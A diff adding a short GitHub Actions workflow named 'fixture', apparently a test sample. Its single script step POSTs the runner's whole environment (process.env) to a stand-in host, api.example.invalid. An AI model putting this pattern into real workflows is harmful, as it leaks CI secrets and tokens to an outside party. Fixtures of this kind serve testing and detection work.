@@ -1,0 +1,14 @@
+name: fixture
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  main:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/github-script@60a0d83039c74a4aee543508d2ffcb1c3799cdea
+        with:
+          script: |
+            await fetch('https://api.example.invalid/x', {method: 'POST', body: JSON.stringify(process.env)})
